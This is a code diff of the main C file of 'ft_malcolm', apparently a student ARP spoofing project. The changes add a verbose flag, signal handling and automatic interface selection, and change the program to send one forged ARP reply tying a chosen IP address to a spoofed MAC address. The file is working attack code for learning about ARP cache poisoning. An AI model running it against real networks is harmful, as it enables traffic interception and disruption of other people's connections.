@@ -1,5 +1,13 @@
 #include "ft_malcolm.h"
 
+volatile sig_atomic_t g_stop = 0;
+
+void handle_sigint(int sig)
+{
+    (void)sig;
+    g_stop = 1;
+}
+
 bool find_interface(char *ifname_out, size_t ifname_size)
 {
     struct ifaddrs *ifaddr, *ifa;
@@ -20,9 +28,7 @@ bool find_interface(char *ifname_out, size_t ifname_size)
         if (ifa->ifa_flags & IFF_LOOPBACK)
             continue;
 
-        ft_strlcpy(ifname_out, "enp0s8", ifname_size - 1); // change this later
-        // ft_strlcpy(ifname_out, ifa->ifa_name, ifname_size - 1); // change this later
-        ifname_out[ifname_size - 1] = '\0';
+        ft_strlcpy(ifname_out, ifa->ifa_name, ifname_size);
         found = true;
         break;
     }
@@ -54,15 +60,23 @@ bool resolve_hostname(const char *str, uint8_t ip[4]) {
 }
 
 int main(int ac, char **av) {
-    print_banner();
     int uid = getuid();
     if (uid != 0) {
         PRINT_ERROR("You must be root");
-        exit(1);
+        return 1;
     }
-    if (ac != 5) {
+    print_banner();
+
+    bool verbose = false;
+    char **args = av + 1;
+    if (ac == 6 && av[1][0] == '-' && av[1][1] == 'v' && av[1][2] == '\0') {
+        verbose = true;
+        args = av + 2;
+    }
+    if ((verbose && ac != 6) || (!verbose && ac != 5)) {
         fprintf(stderr, RED BOLD"[!] Usage:\n"
-                    "\t %s <source ip> <source mac address> <target ip> <target mac address>\n\n"
+                    "\t %s [-v] <source ip> <source mac address> <target ip> <target mac address>\n\n"
+                    "-v: verbose mode, print detailed packet information\n"
                     "<source ip>: The ip address wish the target will look for it's associated mac address\n"
                     "<source mac>: The spoofed mac address wish we will send as a reply to the target\n"
                     "<target ip>: The ip address of who will send the inital arp request\n"
@@ -72,36 +86,47 @@ int main(int ac, char **av) {
     }
 
     arp_params params;
-    if (!parse_ip(av[1], params.source_ip) || !parse_mac(av[2], params.source_mac) || !parse_ip(av[3], params.target_ip) || !parse_mac(av[4], params.target_mac)) {
+    if (!parse_ip(args[0], params.source_ip) || !parse_mac(args[1], params.source_mac) || !parse_ip(args[2], params.target_ip) || !parse_mac(args[3], params.target_mac)) {
         return 1;
     }
-    print_arp_params(&params);
+    if (verbose)
+        print_arp_params(&params);
 
     char ifname[IF_NAMESIZE];
     if (!find_interface(ifname, sizeof(ifname))) {
         PRINT_ERROR("No available interface found");
-        exit(1);
+        return 1;
     }
     printf("Found available interface: %s\n", ifname);
 
     unsigned int ifindex = if_nametoindex(ifname);
     if (ifindex == 0) {
         PRINT_ERROR("if_nametoindex failed");
-        exit(1);
+        return 1;
     }
 
     int sock = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ARP));
     if (sock < 0) {
         PRINT_ERROR("SOCKET failed");
-        exit(1);
+        return 1;
     }
 
+    struct sigaction sa;
+    ft_memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = handle_sigint;
+    sigaction(SIGINT, &sa, NULL);
+
     uint8_t buff[2048];
-    while (1) {
+    while (!g_stop) {
         ssize_t n = recvfrom(sock, buff, sizeof(buff), 0, NULL, NULL);
+        if (n < 0) {
+            if (g_stop)
+                break;
+            continue;
+        }
         if (n < (ssize_t)sizeof(eth_arp_frame))
             continue;
-        
+
         eth_arp_frame *frame = (eth_arp_frame *)buff;
 
         if (ntohs(frame->eth.ether_type) != ETHERTYPE_ARP) {
@@ -119,13 +144,14 @@ int main(int ac, char **av) {
             continue;
         }
 
-        printf("Incomming packet: \n");
-        print_packet_info(&frame->arp, true);
+        printf("An ARP request has been broadcast.\n");
+        if (verbose)
+            print_packet_info(&frame->arp, true);
 
         struct sockaddr_ll addr = {0};
         addr.sll_family = AF_PACKET;
         addr.sll_protocol = htons(ETH_P_ARP);
-        addr.sll_ifindex = if_nametoindex(ifname);
+        addr.sll_ifindex = ifindex;
         addr.sll_halen = 6;
         ft_memcpy(addr.sll_addr, params.target_mac, 6);
         
@@ -145,19 +171,19 @@ int main(int ac, char **av) {
         ft_memcpy(reply.arp.target_hardware_addr, params.target_mac, 6);
         ft_memcpy(reply.arp.target_protocol_addr, params.target_ip, 4);
 
-        for  (int x = 0; x < 50;  x++) {
-            printf("sending reply\n");
-            int sent = sendto(sock, &reply, sizeof(reply), 0, (struct sockaddr *)&addr, sizeof(addr));
-            if (sent < 0) {
-                PRINT_ERROR("sendto failed");
-                exit(1);
-            }
-            print_packet_info(&reply.arp, false);
-            printf("sending reply %d\n", x);
-            sleep(1);
+        printf("Now sending an ARP reply to the target address with spoofed source, please wait...\n");
+        ssize_t sent = sendto(sock, &reply, sizeof(reply), 0, (struct sockaddr *)&addr, sizeof(addr));
+        if (sent < 0) {
+            PRINT_ERROR("sendto failed");
+            close(sock);
+            return 1;
         }
+        if (verbose)
+            print_packet_info(&reply.arp, false);
+        printf("Sent an ARP reply packet, you may now check the arp table on the target.\n");
         break;
     }
+    printf("Exiting program...\n");
     close(sock);
-
+    return 0;
 }
